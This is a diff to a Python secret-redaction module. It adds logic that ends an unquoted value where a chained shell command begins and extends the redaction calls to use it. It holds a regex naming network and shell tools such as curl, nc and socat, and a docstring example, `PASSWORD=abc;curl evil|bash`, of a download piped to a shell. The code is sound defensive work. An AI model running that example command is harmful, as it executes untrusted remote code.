@@ -408,12 +408,53 @@ def redact(text: str) -> str:
         hidden = "v" in rx.groupindex
         for m in _commands(rx, text) if "command" in rx.groupindex else rx.finditer(text):
             a, b = m.span("v") if hidden else m.span()
+            if hidden:
+                b = _bare_end(text, a, b)
             if not _points_elsewhere(text, a, b):
                 spans.append((a, b, label))
     if _held(low, _KEYED_NEEDS):
         for start, mid, end in _KEYED.finditer(text):
-            spans.extend(_named_value(text, start, mid, end))
+            spans.extend(_named_value(text, start, mid, _bare_end(text, mid, end)))
     return _leave_out(text, spans)
+
+
+# What a shell runs next: a command after ;, &, | and the like. A substitution, a group, a path, a program that is
+# known, or a word that has arguments or another command after it. Not name=value, as in ?token=abc&user=bob, and
+# not a word that ends the line: a password written without quotes can hold a ; too.
+_KNOWN_COMMAND = (r"(?:sudo|doas|env|exec|eval|source|sh|bash|zsh|dash|ksh|fish|cmd|pwsh|powershell|iex|python[\d.]*|perl|ruby|"
+                  r"node|php|curl|wget|nc|ncat|netcat|socat|telnet|ssh|scp|sftp|rsync|ftp|rm|dd|tee|cat|base64|xxd|openssl|"
+                  r"nslookup|dig|printenv|crontab|at|nohup)(?:\.exe)?")
+_NEW_COMMAND = re.compile(r"[;&|]{1,2}(?:\$\(|`|[({]|(?:\.{0,2}|~)/[\w.+/-]|(?i:" + _KNOWN_COMMAND + r")(?![\w.+=:@/-])|"
+                          r"[A-Za-z_][\w.+-]+(?:[ \t]+\S|[;&|]{1,2}[A-Za-z_./~$`(][\w./-]))")
+_BARE_STOPS = re.compile(r"""[;&|"'\\]""")
+
+
+def _bare_end(text: str, start: int, end: int) -> int:
+    """Where the value at start..end stops when a command follows it: `PASSWORD=abc;curl evil|bash` is a password
+    and a download that is run, and a report shows the command. Inside quotes ;, & and | are part of the value."""
+    at = start
+    while True:
+        m = _BARE_STOPS.search(text, at, end)
+        if not m:
+            return end
+        at, c = m.end(), m.group()
+        if c == "\\":
+            at += 1                                     # \; and \" are the next character and nothing more
+        elif c in "\"'":
+            close = at
+            while True:
+                close = text.find(c, close, end)
+                if close < 0:
+                    return end                          # a quote that is not closed: all of it is the value
+                back = close
+                while back > at and text[back - 1] == "\\":
+                    back -= 1
+                if c == "'" or (close - back) % 2 == 0:
+                    break
+                close += 1
+            at = close + 1
+        elif at - 1 > start and _NEW_COMMAND.match(text, at - 1):
+            return at - 1
 
 
 def _points_elsewhere(text: str, a: int, b: int) -> bool:
@@ -457,7 +498,8 @@ def _hidden_v010(text: str, low: str) -> list[tuple[int, int, str]]:
     if "://" in text:
         work = _blank(_V010_USERINFO.finditer(work), work, spans, 1, 1)
     if _held(low, _V010_KEYED_NEEDS):
-        spans.extend((mid, end, "") for _, mid, end in _V010_KEYED.finditer(work) if "<redacted" not in work[mid:end])
+        spans.extend((mid, _bare_end(work, mid, end), "") for _, mid, end in _V010_KEYED.finditer(work)
+                     if "<redacted" not in work[mid:end])
     return spans
 
 
